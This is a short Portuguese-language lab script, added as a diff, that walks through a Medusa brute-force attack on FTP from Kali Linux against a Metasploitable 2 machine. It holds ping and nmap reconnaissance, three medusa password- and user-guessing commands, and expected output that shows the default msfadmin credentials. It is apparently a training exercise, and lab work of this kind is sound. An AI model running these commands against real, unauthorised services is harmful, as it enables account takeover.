@@ -1,0 +1,30 @@
+# ===============================================
+# EXEMPLO DE TESTE DE FORÇA BRUTA COM MEDUSA (FTP)
+# ===============================================
+# Simulação de ataque de força bruta no serviço FTP
+# Máquina atacante: Kali Linux
+# Máquina alvo: Metasploitable 2
+# =================================================
+
+# 1. Verificar se o host está ativo
+ping 192.168.56.102
+
+# 2. Checar se a porta FTP (21) está aberta
+nmap -p 21 192.168.56.102
+
+# 3. Ataque de força bruta com usuário fixo e lista de senhas
+medusa -h 192.168.56.102 -u msfadmin -P wordlists/simples.txt -M ftp
+
+# 4. Teste alternativo com lista de usuários e senha fixa
+medusa -h 192.168.56.102 -U wordlists/users.txt -p 123456 -M ftp
+
+# 5. Exemplo com saída detalhada
+medusa -h 192.168.56.102 -u msfadmin -P wordlists/simples.txt -M ftp -v 6
+
+# RESULTADO ESPERADO (com credenciais padrão):
+#  ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: msfadmin Password: msfadmin
+
+
+# OBS:
+# - IP utilizado é exemplo. Ajustar conforme rede local.
+# - DVWA pode ser usada para validar os mesmos usuários.
